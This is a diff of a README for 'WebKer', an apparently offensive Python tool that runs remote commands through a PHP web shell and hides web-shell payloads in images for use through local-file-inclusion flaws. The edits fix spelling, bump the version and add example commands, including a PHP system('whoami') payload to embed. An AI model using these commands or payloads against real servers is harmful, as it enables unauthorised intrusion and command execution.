@@ -1,8 +1,8 @@
-<img width="2560" height="1274" alt="carbon (5)" src="https://github.com/user-attachments/assets/d76b65d6-d768-4173-9325-8117d9d88165" />
+<img width="2296" height="1274" alt="carbon read" src="https://github.com/user-attachments/assets/7dc277fa-2fb0-41c8-9622-d1760298713c" />
 
 <hr/>
 
-![version-1.1.1](https://img.shields.io/badge/version-1.1.1-green)
+![version-1.1.2](https://img.shields.io/badge/version-1.1.2-green)
 [![MIT](https://img.shields.io/badge/license-MIT-blue)](https://img.shields.io/badge/license-MIT-blue)
 [![Python3](https://img.shields.io/badge/language-Python3-red)](https://img.shields.io/badge/language-Python3-red)
 
@@ -19,7 +19,7 @@ This project is also a way for me to learn, experiment, and share what I build w
 ## Features
 
 - Do RCE via web & cli (PHP & Python)
-- Insert web shell payload via image (steganografi)
+- Insert web shell payload via image (steganography)
 - Analyze metadata image
 
 ## Install
@@ -45,7 +45,7 @@ python3 webker.py -u "http://example.com/webker.php"
 - Do RCE via CLI
 
 ```
-# GET method 
+# GET method
 
 python3 webker.py -u "http://example.com/webker.php?cmd=" -p cmd -m "GET" --cookie="<YOUR COOKIE>" (cookie is optional)
 
@@ -54,19 +54,19 @@ python3 webker.py -u "http://example.com/webker.php?cmd=" -p cmd -m "GET" --cook
 python3 webker.py -u "http://example.com/webker.php" -m "POST" --cookie="<YOUR COOKIE>" (cookie is optional)
 ```
 
-- Analyze Image 
+- Analyze Image
 
 ```
-python3 webker.py -a <IMAGE>
+python3 webker.py -a example.png
 ```
 
-- Steganografi And Insert Payload
+- Steganography And Insert Payload
 
 ```
-python3 webker.py -s <IMAGE> --payload <YOUR PAYLOAD>
+python3 webker.py -s example.png --payload "<?php system('whoami'); ?>" (You can change your own payload)
 ```
 
-<p>These commands <i>(Analyze / Steganografi And Insert Payload)</i> when embedding a web shell payload into an image and attempting to execute it through an LFI vulnerability. This technique can be used as an additional attack vector when the target is vulnerable to LFI. WebKer provides support for this functionality.
+<p>These commands <i>(Analyze / Steganography And Insert Payload)</i> when embedding a web shell payload into an image and attempting to execute it through an LFI vulnerability. This technique can be used as an additional attack vector when the target is vulnerable to LFI. WebKer provides support for this functionality.
 Note, if you using these commands, then your system should be have exiftool. You can download here <a href="https://exiftool.org/" target="_blank">link</a>.</p>
 
 - Update
